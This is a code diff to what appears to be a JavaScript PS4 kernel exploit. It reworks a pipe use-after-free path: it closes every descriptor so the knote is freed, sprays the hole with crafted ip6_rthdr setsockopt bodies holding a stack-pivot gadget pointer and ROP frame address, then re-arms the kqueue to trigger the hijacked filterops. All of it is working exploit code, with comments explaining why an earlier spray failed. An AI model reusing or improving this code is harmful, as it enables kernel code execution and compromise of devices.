@@ -439,30 +439,46 @@ function shooter(gad) {
     const hh = host();
 
     if (!useDevice && _is1404) {
-      // ── PIPE-UAF PATH: multi-strategy setsockopt spray ─────────────────────────
-      // body bytes sent directly as setsockopt optval — kernel copyin to freed slot.
-      // body[0x38]=pivot_va is kn_fop. No SMAP on PS4 Jaguar: kernel deref's
-      // userspace body ptr as filterops*, calls body[f_event_off] = pivot gadget.
-      // Matrix: 3 sizes (96/104/112) x 4 optname variants = 12 combos across attempts.
+      // ── PIPE-UAF PATH ────────────────────────────────────────────────────
+      // The knote armed above hangs off this pipe. It is only torn down when
+      // the *last* reference to the pipe is dropped. The old version closed
+      // a single dup (doomed) and left pipeR, pipeW and every seed dup open,
+      // so the pipe -- and the knote -- stayed alive and the spray had no
+      // hole to fill. That is the `queue=0` / "the spray did not take" loop.
+      //
+      // So: take the spares first (after the free the fd is gone), then drop
+      // every descriptor that references the pipe, then spray the hole with
+      // a 96/104/112 byte ip6_rthdr copyin and re-arm the queue.
       const knoteSz = KNOTE_SIZES[_knoteSizeIdx % 3];
-      const optVar  = Math.floor(_knoteSizeIdx / 3) % 4;
-      const SPRAY_OPTS = [
-        [17, 0x80  ],   // 0: IPPROTO_UDP + 0x80 (original path)
-        [1,  0x1002],   // 1: SOL_SOCKET  + SO_RCVBUF
-        [0,  0x0D  ],   // 2: IPPROTO_IP  + IP_MULTICAST_IF
-        [1,  0x0800],   // 3: SOL_SOCKET  + SO_LABEL
-      ];
-      const [spLvl, spOpt] = SPRAY_OPTS[optVar];
-      say("    [spray] setsockopt body, sz=" + knoteSz
-          + " lvl=" + spLvl + " opt=0x" + spOpt.toString(16)
-          + " combo=" + _knoteSizeIdx);
+      say("    [spray] ip6_rthdr body, sz=" + knoteSz + " combo=" + _knoteSizeIdx);
 
       const bodyS = alloc(knoteSz);
       wipe(bodyS, knoteSz);
-      pokeAt(bodyS, 0x38 < knoteSz ? 0x38 : knoteSz - 8, this.g.pivot);
+      // type-0 routing header: ip6r_len = payload/8, ip6r_segleft = len/2.
+      // Without these the copyin rejects the optval and nothing is sprayed.
+      if (knoteSz >= 0x30) { bodyS.u8[1] = 12; bodyS.u8[3] = 6; }
+      pokeAt(bodyS, 0x38, this.g.pivot);
       if (0x58 + 8 <= knoteSz) pokeAt(bodyS, 0x58, frame.at);
 
+      for (let i = 0; i < TUNE.spare; i++) {
+        const d = sc(S.dup, pipeR).i32;
+        if (d >= 0) this.devs.push(d);
+      }
+
       const socks = [];
+
+      // Drop the whole pipe: every dup plus both original ends, then doomed.
+      // Nothing here references the pipe afterwards, so the knote is released.
+      for (let i = 0; i < this.devs.length; i++) {
+        try { sc(S.close, this.devs[i]); } catch (eCl) {}
+      }
+      this.devs.length = 0;
+      try { sc(S.close, doomed); } catch (eDm) {}
+
+      // Create the spray sockets AFTER the free so they reuse the descriptor
+      // numbers we just released -- including `watched`. The re-arm at the end
+      // then resolves that number again instead of failing with EBADF, and the
+      // stale knote is the one kqueue_register walks.
       for (let i = 0; i < TUNE.sprays; i++) {
         const fd = sc(S.socket, 2, 2, 0).i32;
         if (fd < 0) break;
@@ -471,25 +487,18 @@ function shooter(gad) {
       say("    [spray] " + socks.length + " sockets ready");
 
       const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-      sc(S.close, doomed);
       for (let i = 0; i < socks.length; i++) {
-        sc(S.setsockopt, socks[i], spLvl, spOpt, bodyS.at, knoteSz);
+        sc(S.setsockopt, socks[i], 41, 51, bodyS.at, knoteSz);
       }
       const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
       this.window = t1 - t0;
       this.batched = 0;
       this.sprayed = socks.length;
 
-      for (let i = 0; i < TUNE.spare; i++) {
-        const d = sc(S.dup, pipeR).i32;
-        if (d >= 0) this.devs.push(d);
-      }
-
       const r = arm();
       for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
       say("    window " + this.window.toFixed(2) + " ms for " + socks.length
-          + " setsockopt[" + spLvl + "/0x" + spOpt.toString(16)
-          + "] sz=" + knoteSz + " combo=" + _knoteSizeIdx);
+          + " setsockopt[41/51] sz=" + knoteSz + " combo=" + _knoteSizeIdx);
       _knoteSizeIdx++;
       return r;
 
